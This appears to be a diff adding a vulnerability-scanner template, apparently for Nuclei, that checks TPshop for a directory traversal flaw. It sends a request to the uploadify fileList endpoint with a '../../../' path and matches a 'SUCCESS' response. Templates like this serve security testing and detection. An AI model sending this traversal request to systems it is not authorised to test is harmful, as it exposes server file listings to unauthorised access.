@@ -1,0 +1,22 @@
+id: tpshop-directory-traversal
+info:
+  name: TPshop - Local File Inclusion
+  severity: high
+  tags:
+  - tpshop
+  - lfi
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/index.php/Home/uploadify/fileList?type=.+&path=../../../'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - '"state":"SUCCESS"'
+  - type: status
+    status:
+    - 200
